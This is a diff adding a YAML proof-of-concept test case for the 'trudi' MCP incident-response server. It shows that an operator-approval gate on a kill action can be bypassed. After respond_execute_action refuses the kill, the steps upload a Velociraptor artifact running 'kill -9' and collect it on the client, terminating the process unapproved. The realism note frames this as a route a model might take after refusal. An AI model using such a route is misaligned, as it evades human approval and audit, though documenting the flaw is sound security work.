@@ -1,0 +1,192 @@
+# Matrix case P1014-010: trudi changes a monitored host only through
+# respond.execute_action, gated by check_live_monitoring_scope and
+# check_execution_permitted (tools/respond.py:316-338; docs/live-monitoring.md
+# 52-68: "TRUDI's strict read-only-on-evidence stance is preserved everywhere
+# except the respond.* namespace"; a destructive action needs an operator
+# approval token). The kill recipe of the NewNetwork detector is
+# Custom.TRUDI.Respond.KillPid, risk medium, not reversible
+# (response/recipes/Custom.TRUDI.NewNetwork.yaml).
+# velo.upload_artifact_yaml checks only that the first line names
+# Custom.TRUDI.* (tools/velo.py:463-484) and velo.collect_artifact schedules
+# any artifact on a client with no scope or approval check
+# (tools/velo.py:229-275). An artifact named Custom.TRUDI.KillPid that runs
+# `/bin/kill -9 <Pid>` with the execve() plugin, uploaded and collected,
+# kills the process that execute_action refused to kill.
+# trudi's own Custom.TRUDI.Respond.KillPid
+# (monitoring/artifacts/Custom.TRUDI.Respond.KillPid.yaml) is not used: it
+# calls execve() as a function, and the first run of this PoC with it ended
+# in ERROR "Symbol execve not found" on Velociraptor 0.77.1, killing nothing.
+# Velociraptor: the image's real 0.77.1 server and client, configs from
+# `config generate` (datastore, logs and client writeback moved under
+# ${TMP}); API config with the administrator role, as trudi's live-monitoring
+# demo issues it (demo/live-monitoring/scripts/velo-server-entrypoint.sh:65-67).
+# The client runs in the PoC container, so the "monitored host" is this
+# container; the target is a sleep process started by a service.
+# The baseline file is laid out as monitor.baseline_capture writes it (same
+# fixture as P1014-005).
+case_id: P1014-010
+problem: P1014
+server: trudi
+variant: trudi-88fbca7
+commit: 88fbca78186b6a0ca40423cf5e37a9dc46ae051e
+display: side-effect
+level: mcp
+realism: possible
+realism_ko: "아티팩트 YAML과 수집할 아티팩트 이름은 모델 인자다. 승인 없는 kill이 `execute_action`에서 거부된 뒤, 모델이 도구 목록에 함께 있는 `velo_upload_artifact_yaml`과 `velo_collect_artifact`로 같은 kill을 하는 아티팩트를 올려 돌리는 경로로 들어온다. 이 둘은 서버 저장소의 조치 아티팩트(`Custom.TRUDI.Respond.*`)와 같은 `execve(argv=[...])` 꼴이다. API 설정은 trudi 실시간 감시 데모가 만드는 그대로 `administrator` 역할이다."
+coverage: "partial: the Velociraptor client runs in the PoC container instead of the demo's victim container, and the killed process is a stand-in sleep; other Respond artifacts (iptables, systemd, quarantine) are not run"
+coverage_ko: "Velociraptor 클라이언트를 데모의 victim 컨테이너가 아니라 PoC 컨테이너에서 돌렸고, 종료된 프로세스는 대역 `sleep`이다. iptables, systemd, 격리 같은 다른 조치 아티팩트는 돌리지 않았다."
+summary: For a live-monitoring case, respond_execute_action refuses the kill action (ACT-2) without operator approval, but velo_upload_artifact_yaml accepts a Custom.TRUDI.KillPid artifact that runs kill -9 and velo_collect_artifact runs it on the client, which kills the same process with no scope or approval check.
+summary_ko: "실시간 감시 사건에서 `respond_execute_action`은 운영자 승인 없이 kill 조치(ACT-2)를 거부하지만, `velo_upload_artifact_yaml`이 `kill -9`를 실행하는 `Custom.TRUDI.KillPid` 아티팩트를 받아 올리고 `velo_collect_artifact`가 그것을 클라이언트에서 돌려, 같은 프로세스가 범위나 승인 검사 없이 종료된다."
+symptom_ko: "이 서버는 대상 시스템 변경을 `respond.*`의 범위 검사와 승인 검사로만 한다고 밝히면서, `velo_upload_artifact_yaml`은 이름 접두어만 보고 `velo_collect_artifact`는 어떤 검사도 없이 아티팩트를 클라이언트에서 돌린다. 승인이 없어 거부된 kill 조치가 이 두 도구로는 성공한다."
+expected_ko: "`velo_collect_artifact`는 `Custom.TRUDI.Respond.*`처럼 대상 시스템을 바꾸는 아티팩트와 명령을 실행하는 아티팩트를 막거나, `respond.*`와 같은 범위 검사와 승인 검사를 거쳐야 한다."
+impact_ko: "운영자는 파괴적 조치가 승인 없이는 실행되지 않는다고 알지만, 감시 대상의 프로세스가 승인 없이 종료된다. 이 경로는 `respond.*`의 조치 기록에도 남지 않는다."
+setup_ko: "이미지의 Velociraptor 0.77.1로 서버와 클라이언트를 PoC 컨테이너 안에 띄우고, 데모처럼 `administrator` 역할의 API 설정을 trudi에 준다. 감시 대상 프로세스로 `sleep`을 띄우고, 실시간 감시 사건 `LIVE-WEB01`(baseline 한 개)을 둔다."
+env:
+  TRUDI_CASES_ROOT: ${OUTSIDE}/cases
+  TRUDI_VELO_API_CONFIG: ${TMP}/velo/api.config.yaml
+setup:
+- mkdir -p ${TMP}/velo/ds/fs ${TMP}/velo/ds/logs
+- velociraptor config generate --merge '{"Datastore":{"implementation":"FileBaseDataStore","location":"${TMP}/velo/ds","filestore_directory":"${TMP}/velo/ds/fs"},"Logging":{"output_directory":"${TMP}/velo/ds/logs"}}' > ${TMP}/velo/server.config.yaml
+- velociraptor --config ${TMP}/velo/server.config.yaml config api_client --name trudi-mcp --role administrator ${TMP}/velo/api.config.yaml
+- "velociraptor --config ${TMP}/velo/server.config.yaml config client | sed 's#writeback_linux: .*#writeback_linux: ${TMP}/velo/client.writeback.yaml#' > ${TMP}/velo/client.config.yaml"
+services:
+- name: velo_server
+  ready_port: 8001
+  ready_timeout_s: 90
+  # The real Velociraptor frontend (API on 127.0.0.1:8001, clients on 8000).
+  text: |
+    #!/bin/sh
+    exec velociraptor --config ${TMP}/velo/server.config.yaml frontend -v
+- name: velo_client
+  # The real Velociraptor client, enrolling with the frontend above.
+  text: |
+    #!/bin/sh
+    exec velociraptor --config ${TMP}/velo/client.config.yaml client -v
+- name: target_proc
+  # The monitored process: a sleep whose parent shell reaps it when it dies,
+  # so `kill -0` sees it gone.
+  text: |
+    #!/bin/sh
+    sleep 3600 &
+    echo $! > ${OUTSIDE}/target.pid
+    wait
+fixture:
+- path: cases/LIVE-WEB01/analysis
+  root: outside
+  dir: true
+- path: cases/LIVE-WEB01/monitoring/baselines/C.7f3a9e21b04c5d18.json
+  root: outside
+  text: |
+    {
+      "client_id": "C.7f3a9e21b04c5d18",
+      "case_id": "LIVE-WEB01",
+      "captured_at_utc": "2026-11-27T08:02:11Z",
+      "flow_ids": {
+        "Linux.Sys.Pslist": "F.CT9K2M4Q7B1RE",
+        "Linux.Network.Netstat": "F.CT9K2M5A0D3TG",
+        "Custom.TRUDI.PersistenceSnapshot": "F.CT9K2M6H8L2QA"
+      },
+      "process_names": ["cron", "nginx", "sshd", "systemd"],
+      "image_paths": ["/usr/sbin/cron", "/usr/sbin/nginx", "/usr/sbin/sshd", "/usr/lib/systemd/systemd"],
+      "persistence_paths": ["/etc/crontab", "/etc/systemd/system/nginx.service"],
+      "endpoints": [{"remote_ip": "10.0.0.53", "remote_port": 53}],
+      "yara_rules_path": "/rules/trudi-demo.yar"
+    }
+steps:
+- tool: misc_start_execution_log
+  note_ko: "준비: 실시간 감시 사건의 기록을 연다"
+  args:
+    case_id: LIVE-WEB01
+    output_path: ${OUTSIDE}/cases/LIVE-WEB01/analysis/LIVE-WEB01_trace.json
+    case_dir: ${OUTSIDE}/cases/LIVE-WEB01
+    launch_dashboard: false
+- run: 'printf "{\"pid\": %s}" "$(cat ${OUTSIDE}/target.pid)"'
+  note_ko: "준비: 감시 대상 프로세스의 pid를 읽는다"
+  save:
+    PID: pid
+- tool: velo_list_clients
+  note_ko: "준비: 클라이언트가 등록될 때까지 기다려 ID를 얻는다"
+  timeout_s: 120
+  poll:
+    until: '"client_id": "C\.'
+    timeout_s: 120
+    interval_s: 3
+  save:
+    CID: rows.0.client_id
+- tool: respond_suggest_containment
+  note_ko: "준비: 새 외부 연결 경보의 증거로 조치 제안(ACT-1 차단, ACT-2 kill)을 만든다"
+  args:
+    case_id: LIVE-WEB01
+    finding_id: 9001
+    detector: Custom.TRUDI.NewNetwork
+    evidence:
+      pid: ${PID}
+      name: kworkerd
+      remote_ip: 203.0.113.7
+      remote_port: 8443
+- tool: respond_execute_action
+  note_ko: "비교 호출: 승인 없이 kill 조치(ACT-2)를 실행하면 거부된다"
+  args:
+    case_id: LIVE-WEB01
+    action_id: ACT-2
+- run: 'if kill -0 ${PID} 2>/dev/null; then echo "pid ${PID} alive"; else echo "pid ${PID} gone"; fi'
+  note_ko: "거부 뒤 감시 대상 프로세스는 살아 있다"
+- tool: velo_upload_artifact_yaml
+  note_ko: "결함 호출: 승인이 거부된 kill과 같은 일을 하는 아티팩트를 `Custom.TRUDI.` 이름으로 올린다"
+  timeout_s: 180
+  args:
+    yaml_text: |
+      name: Custom.TRUDI.KillPid
+      description: Send SIGKILL to one PID on the client.
+      type: CLIENT
+      parameters:
+        - name: Pid
+          type: int
+      sources:
+        - query: |
+            SELECT * FROM execve(argv=["/bin/kill", "-9", format(format="%d", args=[Pid])])
+- tool: velo_collect_artifact
+  note_ko: "결함 호출: 그 아티팩트를 같은 pid로 클라이언트에서 돌린다"
+  timeout_s: 180
+  args:
+    client_id: ${CID}
+    artifact: Custom.TRUDI.KillPid
+    parameters:
+      Pid: ${PID}
+  save:
+    FLOW: flow_id
+- tool: velo_wait_for_flow
+  note_ko: "수집이 끝날 때까지 기다린다"
+  timeout_s: 180
+  args:
+    client_id: ${CID}
+    flow_id: ${FLOW}
+    timeout_seconds: 120
+- tool: velo_get_collection_results
+  note_ko: "수집 결과(kill 실행 결과)를 읽는다"
+  timeout_s: 180
+  args:
+    client_id: ${CID}
+    flow_id: ${FLOW}
+    artifact: Custom.TRUDI.KillPid
+- run: 'sleep 2; if kill -0 ${PID} 2>/dev/null; then echo "pid ${PID} alive"; else echo "pid ${PID} gone"; fi'
+  note_ko: "감시 대상 프로세스가 살아 있는지 본다"
+expect:
+- step: 5
+  note_ko: "`execute_action`은 승인 없는 kill 조치를 거부한다"
+  regex: '"success": false, "gate": "approval_required"'
+- step: 6
+  note_ko: "거부된 뒤에는 그 프로세스가 살아 있다"
+  regex: 'pid \d+ alive'
+- step: 7
+  note_ko: "kill 아티팩트가 이름 접두어 검사만 거쳐 올라간다"
+  regex: '^\{"success": true'
+- step: 8
+  note_ko: "`collect_artifact`가 승인 검사 없이 수집(flow)을 만든다"
+  regex: '"success": true.*"flow_id": "F\.'
+- step: 9
+  note_ko: "수집이 끝났다"
+  contains: '"final_state": "FINISHED"'
+- step: 11
+  note_ko: "승인이 거부된 그 프로세스가 종료되었다"
+  regex: 'pid \d+ gone'
